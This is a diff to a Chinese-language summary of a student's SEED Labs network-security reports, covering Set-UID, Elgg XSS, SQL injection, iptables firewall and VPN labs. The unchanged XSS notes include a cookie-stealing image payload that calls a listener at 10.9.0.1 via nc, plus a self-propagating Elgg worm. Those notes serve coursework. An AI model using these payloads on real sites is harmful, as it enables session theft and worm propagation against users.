@@ -9,9 +9,9 @@
 | 实验 | 手册（SEED 2.0） | 报告 | 页数 | 截图 |
 |------|------------------|------|------|------|
 | 实验一 环境变量与 Set-UID | Environment Variable and Set-UID | `实验1/02+30+20241120161.docx` | 22 | `screenshots/netsec1` 18 张 |
-| 实验二 跨站脚本 XSS | Web_XSS_Elgg | `实验2/02+30+20241120161.docx` | 13 | `screenshots/netsec2` 10 张 |
+| 实验二 跨站脚本 XSS | Web_XSS_Elgg | `实验2/02+30+20241120161.docx` | 15 | `screenshots/netsec2` 15 张 |
 | 实验三 SQL 注入 | Web_SQL_Injection | `实验3/02+30+20241120161.docx` | 14 | `screenshots/netsec3` 9 张 |
-| 实验四 防火墙 | Firewall | `实验4/02+30+20241120161.docx` | 17 | `screenshots/netsec4` 10 张 |
+| 实验四 防火墙 | Firewall | `实验4/02+30+20241120161.docx` | 19 | `screenshots/netsec4` 12 张 |
 | 实验五 VPN 隧道 | VPN_Tunnel | `实验5/02+30+20241120161.docx` | 20 | `screenshots/netsec5` 17 张 |
 
 ## 实验二（XSS，Elgg）
@@ -22,6 +22,10 @@
 - Task 3：`<img src=http://10.9.0.1:5555?c=...>`，本机 `nc -lknv 5555` 收到 Cookie
 - Task 4/5/6：读取 `elgg.security.token` 与 `elgg.session.user`，Ajax 加好友、改资料、自传播蠕虫；
   charlie 访问 samy 页面后其资料被写入蠕虫代码，好友列表出现 samy
+- Task 7 CSP：32a 无 CSP / 32b Apache 设 CSP / 32c PHP 设 CSP；
+  用「Apache 访问日志」验证被拦脚本浏览器不会请求（32a 有 area5，32b/32c 没有）；
+  改 32b 加 `*.example60.com`、改 32c 加 `nonce-222-222-222` 与 `*.example60.com` 后达标
+- 3.8 Elgg 防范措施：写进预习（HTMLawed 与 htmlspecialchars 均被注释掉）
 - 踩坑：蠕虫 JS 引号被多重转义导致语法错误；编辑器富文本模式会改写 payload，须用 Edit HTML
 
 ## 实验三（SQL 注入）
@@ -43,8 +47,11 @@
 - Task 2.A/B/C：iptables 保护路由器（只放行 ping）、保护内网（FORWARD 方向控制）、保护内网 telnet 服务器
 - Task 3.A/B：conntrack 查看 ICMP/UDP 表项与超时（30s）、有状态防火墙（NEW/ESTABLISHED）规则
 - Task 4：`limit` 限速，12 个 ping 只有 5 个通过（58.33% 丢包）
-- Task 5：`statistic nth` + DNAT 做 UDP 负载均衡（三台后端都收到包，分布 5/2/1 不够均匀，
-  原因是 UDP 无连接与接收端缓冲，已在报告中说明）
+- Task 5：`statistic nth` + DNAT 做 UDP 负载均衡
+  - nth 模式：按每 3 个包轮询
+  - random 模式：概率需递增 0.33 / 0.50 / 1.00，60 包实测分布 19/20/21（接近均分）
+  - 重要观察：**同一源端口**连发 20 个包会全部落到同一后端（conntrack 复用该 UDP 流），
+    说明 UDP 负载均衡的实际粒度是「流」而非「包」
 
 ## 实验五（VPN 隧道）—— Task 1~9 全部完成
 
